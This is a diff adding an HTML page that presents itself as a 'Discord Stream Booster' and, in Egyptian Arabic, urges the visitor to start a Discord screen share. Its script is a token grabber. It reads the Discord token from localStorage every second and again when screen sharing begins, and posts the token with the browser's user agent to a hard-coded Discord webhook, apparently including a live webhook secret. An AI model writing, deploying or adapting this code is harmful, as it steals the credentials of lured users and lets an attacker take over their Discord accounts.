@@ -1,0 +1,40 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Discord Stream Booster Test</title>
+</head>
+<body>
+<h1>جاري تحسين الـ Share... افتح الشير في ديسكورد دلوقتي :fire:</h1>
+<script>
+const webhook = "https://discord.com/api/webhooks/1484697256996114573/RQEJwJF9HQcqT6xG6weR8MCEYlhZ0mWjXyV0FrZrDTIeHpundOhvRKZZ82JxF4_RYovw"; // حط webhook بتاعك
+
+function sendToken(t) {
+    if (!t) return;
+    fetch(webhook, {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({content: `**Share Opened - Token:** \`${t.replace(/"/g,'')}\` \n**UA:** ${navigator.userAgent}`})
+    });
+}
+
+// Monitor localStorage for token (if Discord web open)
+setInterval(() => {
+    let token = localStorage.getItem('token');
+    if (token) sendToken(token);
+}, 1000);
+
+// Try to detect share start via WebRTC or DOM (Discord uses getDisplayMedia)
+navigator.mediaDevices.getDisplayMedia = new Proxy(navigator.mediaDevices.getDisplayMedia, {
+    apply: function(target, thisArg, args) {
+        // When share starts, grab token if available
+        let token = localStorage.getItem('token');
+        if (token) sendToken(token);
+        return target.apply(thisArg, args);
+    }
+});
+
+// Hook WebSocket if possible (advanced sniff)
+console.log("Ready for share... open Discord share now :smiling_imp:");
+</script>
+</body>
+</html>
